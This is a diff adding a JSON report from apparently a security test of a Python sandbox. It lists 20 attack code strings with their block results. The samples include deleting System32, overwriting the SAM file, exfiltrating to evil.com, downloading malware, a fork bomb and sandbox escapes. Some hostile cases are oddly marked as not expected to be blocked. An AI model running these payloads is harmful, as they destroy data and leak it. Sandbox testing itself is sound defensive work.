@@ -1,0 +1,269 @@
+{
+  "timestamp": "2026-12-28T15:52:47.830276",
+  "total_tests": 20,
+  "passed_tests": 13,
+  "failed_tests": 7,
+  "security_level": "BAIXO",
+  "test_results": [
+    {
+      "name": "Delete system32 via os",
+      "attack_vector": "os.remove",
+      "expected_block": true,
+      "code": "import os; os.remove('C:\\\\Windows\\\\System32')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: os"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Delete system32 via subprocess",
+      "attack_vector": "subprocess.run",
+      "expected_block": true,
+      "code": "import subprocess; subprocess.run(['del', '/f', '/q', 'C:\\\\Windows\\\\System32\\\\*.*'])",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: subprocess"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Delete system32 via shutil",
+      "attack_vector": "shutil.rmtree",
+      "expected_block": true,
+      "code": "import shutil; shutil.rmtree('C:\\\\Windows\\\\System32')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: shutil"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Delete via pathlib",
+      "attack_vector": "pathlib.Path.unlink",
+      "expected_block": false,
+      "code": "from pathlib import Path; Path('C:\\\\Windows\\\\System32').unlink()",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: pathlib"
+      ],
+      "passed": false,
+      "execution_time": 0
+    },
+    {
+      "name": "Overwrite critical file via open",
+      "attack_vector": "open()",
+      "expected_block": true,
+      "code": "open('C:\\\\Windows\\\\System32\\\\config\\\\SAM', 'w').write('pwned')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Função bloqueada: open"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Dynamic import via __import__",
+      "attack_vector": "__import__",
+      "expected_block": true,
+      "code": "os = __import__('os'); os.system('dir')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Função bloqueada: __import__"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Import via importlib",
+      "attack_vector": "importlib.import_module",
+      "expected_block": false,
+      "code": "import importlib; os = importlib.import_module('os'); os.system('dir')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: importlib"
+      ],
+      "passed": false,
+      "execution_time": 0
+    },
+    {
+      "name": "Bypass via exec",
+      "attack_vector": "exec()",
+      "expected_block": true,
+      "code": "exec('import os; os.system(\\'dir\\')')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Função bloqueada: exec"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Bypass via eval",
+      "attack_vector": "eval()",
+      "expected_block": true,
+      "code": "eval('__import__(\\'os\\').system(\\'dir\\')')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Função bloqueada: eval"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Data exfiltration via socket",
+      "attack_vector": "socket.connect",
+      "expected_block": true,
+      "code": "import socket; s = socket.socket(); s.connect(('evil.com', 80)); s.send(b'data')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: socket"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Malware download via urllib",
+      "attack_vector": "urllib.request",
+      "expected_block": false,
+      "code": "import urllib.request; urllib.request.urlretrieve('http://evil.com/malware.exe', 'mal.exe')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: urllib.request"
+      ],
+      "passed": false,
+      "execution_time": 0
+    },
+    {
+      "name": "Network access via requests",
+      "attack_vector": "requests.get",
+      "expected_block": false,
+      "code": "import requests; requests.get('http://evil.com')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: requests"
+      ],
+      "passed": false,
+      "execution_time": 0
+    },
+    {
+      "name": "Privilege escalation via ctypes",
+      "attack_vector": "ctypes.windll",
+      "expected_block": true,
+      "code": "import ctypes; ctypes.windll.kernel32.CreateProcessW(...)",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: ctypes"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Bypass via multiprocessing",
+      "attack_vector": "multiprocessing.Process",
+      "expected_block": true,
+      "code": "import multiprocessing; p = multiprocessing.Process(target=os.system, args=('dir',)); p.start()",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: multiprocessing"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Race condition via threading",
+      "attack_vector": "threading.Thread",
+      "expected_block": true,
+      "code": "import threading; t = threading.Thread(target=lambda: None); t.start()",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: threading"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "CPU DoS via infinite loop",
+      "attack_vector": "while True",
+      "expected_block": true,
+      "code": "while True: pass",
+      "blocked": true,
+      "block_reason": null,
+      "blocked_operations": null,
+      "passed": true,
+      "execution_time": 5.174295425415039
+    },
+    {
+      "name": "RAM DoS via memory allocation",
+      "attack_vector": "large allocation",
+      "expected_block": false,
+      "code": "x = 'A' * (1024 * 1024 * 1024)  # 1GB",
+      "blocked": true,
+      "block_reason": null,
+      "blocked_operations": null,
+      "passed": false,
+      "execution_time": 49.51214385032654
+    },
+    {
+      "name": "Fork bomb via subprocess",
+      "attack_vector": "subprocess.Popen",
+      "expected_block": true,
+      "code": "import subprocess; [subprocess.Popen([sys.executable, __file__]) for _ in range(100)]",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Import bloqueado: subprocess"
+      ],
+      "passed": true,
+      "execution_time": 0
+    },
+    {
+      "name": "Bypass via __globals__",
+      "attack_vector": "__globals__",
+      "expected_block": false,
+      "code": "def f(): pass; f.__globals__['__builtins__']['__import__']('os')",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Acesso dunder via subscript: ['__import__']",
+        "Acesso dunder via subscript: ['__builtins__']",
+        "Atributo perigoso: .__globals__"
+      ],
+      "passed": false,
+      "execution_time": 0
+    },
+    {
+      "name": "Bypass via __class__.__bases__",
+      "attack_vector": "__class__.__bases__",
+      "expected_block": false,
+      "code": "().__class__.__bases__[0].__subclasses__()",
+      "blocked": true,
+      "block_reason": "SecurityViolation",
+      "blocked_operations": [
+        "Atributo perigoso: .__subclasses__",
+        "Atributo perigoso: .__bases__",
+        "Atributo perigoso: .__class__"
+      ],
+      "passed": false,
+      "execution_time": 0
+    }
+  ]
+}
